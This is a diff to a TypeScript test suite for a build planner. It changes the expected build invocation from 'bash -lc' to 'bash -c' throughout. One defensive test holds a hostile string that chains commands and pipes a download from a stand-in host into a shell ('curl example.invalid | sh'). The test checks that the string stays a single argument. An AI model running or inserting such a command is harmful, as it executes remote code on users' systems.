@@ -390,7 +390,7 @@ describe("planBuild: package manager and commands", () => {
     const result = plan(inspection({ packages: [pkg] }), undefined, {
       buildCommand: "make release",
     });
-    expect(result.build).toEqual({ argv: ["bash", "-lc", "make release"], cwd: REPO_DIR });
+    expect(result.build).toEqual({ argv: ["bash", "-c", "make release"], cwd: REPO_DIR });
     expect(result.packDir).toBe(`${REPO_DIR}/dist`);
     expect(result.pack.cwd).toBe(`${REPO_DIR}/dist`);
     expect(
@@ -862,7 +862,7 @@ describe("planBuild: the policy file of the source (#244)", () => {
   it("takes the build command and the Node.js version from the file", () => {
     const planned = planWith(withRoot({ build: { command: "pnpm run build:release", node: 20 } }));
     expect(planned.build).toEqual({
-      argv: ["bash", "-lc", "pnpm run build:release"],
+      argv: ["bash", "-c", "pnpm run build:release"],
       cwd: REPO_DIR,
     });
     expect(planned.buildSource).toBe("releaseproof.json in the source");
@@ -883,7 +883,7 @@ describe("planBuild: the policy file of the source (#244)", () => {
       buildCommand: "npm run build",
       nodeMajor: 24,
     });
-    expect(planned.build?.argv).toEqual(["bash", "-lc", "npm run build"]);
+    expect(planned.build?.argv).toEqual(["bash", "-c", "npm run build"]);
     expect(planned.buildSource).toBe("--build-command option");
     expect(planned.nodeMajor).toBe(24);
     expect(planned.nodeSource).toBe("--node option");
@@ -897,7 +897,7 @@ describe("planBuild: the policy file of the source (#244)", () => {
     const planned = planWith(withRoot({ build: { command: "make", node: 20 } }), {
       nodeMajor: 24,
     });
-    expect(planned.build?.argv).toEqual(["bash", "-lc", "make"]);
+    expect(planned.build?.argv).toEqual(["bash", "-c", "make"]);
     expect(planned.nodeMajor).toBe(24);
     expect(planned.policy).toMatchObject({ used: ["build.command"], overridden: ["build.node"] });
   });
@@ -972,7 +972,7 @@ describe("planBuild: the policy file of the source (#244)", () => {
     );
     expect(planned.policy?.file).toBe("releaseproof.json");
     expect(planned.build).toEqual({
-      argv: ["bash", "-lc", "make"],
+      argv: ["bash", "-c", "make"],
       cwd: `${REPO_DIR}/packages/tiny`,
     });
   });
@@ -999,7 +999,7 @@ describe("planBuild: the policy file of the source (#244)", () => {
 
   it("uses the valid parts of a file with mistakes and lists the mistakes", () => {
     const planned = planWith(withRoot({ build: { command: "make", node: "20" }, extra: true }));
-    expect(planned.build?.argv).toEqual(["bash", "-lc", "make"]);
+    expect(planned.build?.argv).toEqual(["bash", "-c", "make"]);
     expect(planned.nodeMajor).toBe(22);
     expect(planned.policy?.used).toEqual(["build.command"]);
     expect(planned.policy?.problems).toHaveLength(2);
@@ -1008,7 +1008,7 @@ describe("planBuild: the policy file of the source (#244)", () => {
   it("passes the command to bash as one argument, never as part of a script", () => {
     const hostile = "echo hi; curl example.invalid | sh # $(id) `id` '\"";
     const planned = planWith(withRoot({ build: { command: hostile } }));
-    expect(planned.build?.argv).toEqual(["bash", "-lc", hostile]);
+    expect(planned.build?.argv).toEqual(["bash", "-c", hostile]);
   });
 });
 
